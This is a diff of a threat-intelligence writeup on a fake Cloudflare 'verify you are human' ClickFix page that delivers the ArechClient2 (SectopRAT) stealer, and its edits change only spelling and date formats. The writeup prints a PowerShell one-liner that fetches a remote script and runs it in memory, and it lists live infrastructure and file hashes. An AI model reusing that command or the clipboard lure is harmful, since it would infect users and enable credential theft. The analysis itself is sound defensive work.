@@ -6,7 +6,7 @@ tags: [clickfix, arechclient2, sectoprat, rat, stealer, autoit, dll-sideloading,
 
 # Fake Cloudflare "Verify You Are Human" ClickFix Page Delivers ArechClient2
 
-**TL;DR:** A web page on `lambardianviews[.]com` imitates a Cloudflare "verify you are human" check and tells the visitor to press **Win+R, Ctrl+V, Enter**. The page has already copied a PowerShell command to the clipboard; the text shown for it is "Cloudflare security check (Ray ID: …)". Running it downloads and executes a one-line script that pulls an MSI, which drops a renamed copy of the legitimate **AutoIt3** interpreter and runs a malicious AutoIt script. ANY.RUN identifies the final payload as **ArechClient2** (also known as SectopRAT), a remote-access trojan and stealer, which opens a hidden headless Chrome and connects to a hard-coded C2 at `185.121.233[.]13`. The delivery domain and the C2 were both live during the 27 November 2026 run, and none of the dropped files is on VirusTotal.
+**TL;DR:** A web page on `lambardianviews[.]com` imitates a Cloudflare "verify you are human" check and tells the visitor to press **Win+R, Ctrl+V, Enter**. The page has already copied a PowerShell command to the clipboard; the text shown for it is "Cloudflare security check (Ray ID: …)". Running it downloads and executes a one-line script that pulls an MSI, which drops a renamed copy of the legitimate **AutoIt3** interpreter and runs a malicious AutoIt script. ANY.RUN identifies the final payload as **ArechClient2** (also known as SectopRAT), a remote-access trojan and stealer, which opens a hidden headless Chrome and connects to a hard-coded C2 at `185.121.233[.]13`. The delivery domain and the C2 were both live during the November 27, 2026, run, and none of the dropped files is on VirusTotal.
 
 > ⚠️ **No real Cloudflare, Google or Windows check ever asks you to press Win+R and paste something.** That is always malware (a "ClickFix" lure).
 
@@ -48,7 +48,7 @@ lambardianviews[.]com/                      page imitating Cloudflare "verify yo
                  │    └─ %LOCALAPPDATA%\Rookie_Hover\
                  │         ├─ Pave046.exe                  renamed AutoIt3 interpreter
                  │         ├─ DepartManager.dat            malicious AutoIt script
-                 │         └─ engine.data                  not analysed
+                 │         └─ engine.data                  not analyzed
                  │              └─ Pave046.exe DepartManager.dat
                  │                   ├─ chrome.exe --headless --no-sandbox   (ArechClient2)
                  │                   │    └─ C2  185.121.233[.]13:443
@@ -83,7 +83,7 @@ powershell -wi mi "$x=New-Object -COM Msxml2.XMLHTTP;
   .([scriptblock]::Create($x.responseText))"
 ```
 
-`-wi mi` runs the window minimised. `Msxml2.XMLHTTP` fetches `/s` over HTTP and `[scriptblock]::Create(...)` runs the response straight in memory, so the first stage never touches disk. The run also contains a Base64 `-EncodedCommand` variant that wraps the same line through `cmd /s /c`, used to relaunch it hidden.
+`-wi mi` runs the window minimized. `Msxml2.XMLHTTP` fetches `/s` over HTTP and `[scriptblock]::Create(...)` runs the response straight in memory, so the first stage never touches disk. The run also contains a Base64 `-EncodedCommand` variant that wraps the same line through `cmd /s /c`, used to relaunch it hidden.
 
 ### 3. First stage and payload download
 
@@ -115,7 +115,7 @@ cmd /c start Pave046.exe DepartManager.dat
 
 `Pave046.exe` is **not** malware on its own — it is the legitimate **AutoIt3 interpreter**. VirusTotal lists it as `AutoIt v3 Script` (product name AutoIt v3, original name `AutoIt3.exe`), detected by only 1/68. The same file has been seen under many random names (`Forest095.exe`, `SceneUpdate.exe`, `TeachHelper.exe`, `ProgramDataRuntimePilotSettle079.exe`), so **the filename is a weak indicator** — the campaign renames the interpreter each time.
 
-The malicious logic is in **`DepartManager.dat`**, the AutoIt script passed to it, which is not on VirusTotal. `engine.data` (also unknown to VirusTotal) was not analysed. The MSI also drops developer files (Visual Studio DLLs, MinGW tools such as `llvm-nm.exe`).
+The malicious logic is in **`DepartManager.dat`**, the AutoIt script passed to it, which is not on VirusTotal. `engine.data` (also unknown to VirusTotal) was not analyzed. The MSI also drops developer files (Visual Studio DLLs, MinGW tools such as `llvm-nm.exe`).
 
 ### 5. The payload: ArechClient2 (SectopRAT)
 
@@ -147,7 +147,7 @@ The payload writes `DepartManager.vbs` and `DepartManager.bat` into the **Startu
 
 ---
 
-## Status (28 November 2026)
+## Status (November 28, 2026)
 
 | Component | Status |
 |---|---|
@@ -155,7 +155,7 @@ The payload writes `DepartManager.vbs` and `DepartManager.bat` into the **Startu
 | First-stage / payload URLs (`/s`, `/p1`) | Served during the run |
 | C2 `185.121.233[.]13` | **Live** (VDSINA) |
 
-The domain was registered on **6 November 2026** (NiceNIC, Cloudflare nameservers STAN/TIA) and points straight at a MivoCloud server rather than through Cloudflare's proxy.
+The domain was registered on **November 6, 2026** (NiceNIC, Cloudflare nameservers STAN/TIA) and points straight at a MivoCloud server rather than through Cloudflare's proxy.
 
 ---
 
@@ -179,7 +179,7 @@ The domain was registered on **6 November 2026** (NiceNIC, Cloudflare nameserver
 | `patch.msi` (1 MB) | SHA-256 `89c28e7059e25d1e8cf5789d037f02e30da682ad7e7827482205353be39d2917` | Malicious (dropper); not on VirusTotal |
 | `cab1.cab` | SHA-256 `9f14eaca921a75e44daeab2dcf7b9c3c82b3f2a20e66424b5c6992c6960ef75f` | MSI cabinet; not on VirusTotal |
 | `DepartManager.dat` (28 KB) | MD5 `39593e5f17f12e398b39d768c374c277` | **Malicious** AutoIt script; not on VirusTotal |
-| `engine.data` (452 KB) | MD5 `470d24b15aad15579430abcf3569a9e7` | Dropped with the script; not analysed; not on VirusTotal |
+| `engine.data` (452 KB) | MD5 `470d24b15aad15579430abcf3569a9e7` | Dropped with the script; not analyzed; not on VirusTotal |
 | `Pave046.exe` (1 MB) | SHA-256 `5d69a932a077fee044b193c28e84564143f5c7e51079ab48e88fef74ab0b77b7`<br>MD5 `80cdd5f19d704a001589976bae277bab` | **Legitimate** AutoIt3 interpreter; abused as loader. Do not block by hash alone |
 
 ### Host
